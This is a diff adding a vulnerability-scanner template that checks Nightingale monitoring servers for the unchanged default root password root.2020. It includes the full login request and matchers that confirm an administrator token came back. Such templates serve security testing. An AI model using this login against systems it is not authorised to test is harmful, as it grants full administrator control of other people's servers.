@@ -1,0 +1,45 @@
+id: nightingale-default-login
+name: Nightingale - Default Login
+author: s4e-io
+severity: high
+description: Nightingale contains a default login caused by every new installation seeding the root administrator account with the fixed password root.2020 without forcing a change, letting attackers log in with full administrator rights.
+tags:
+- nightingale
+- n9e
+- default-login
+- nuclei
+references:
+- https://github.com/ccfos/nightingale/blob/v9.3.0/README.md
+- https://github.com/ccfos/nightingale/blob/v9.3.0/docker/initsql/a-n9e.sql
+- https://github.com/ccfos/nightingale/blob/v9.3.0/pkg/ormx/database_init.go
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  remediation: 'Change the password of the root account after installation, or disable it and use LDAP, OIDC or another SSO login.
+
+    '
+  imported-from: nuclei
+variables:
+  username: root
+  password: root.2020
+requests:
+- raw:
+  - 'POST /api/n9e/auth/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"root","password":"root.2020"}'
+  redirects: true
+  max-redirects: 2
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "\"access_token\"", "\"refresh_token\"", "\"roles\":[\"Admin\"]", "\"admin\":true")
+    - contains(content_type, "json")
+    - status_code == 200
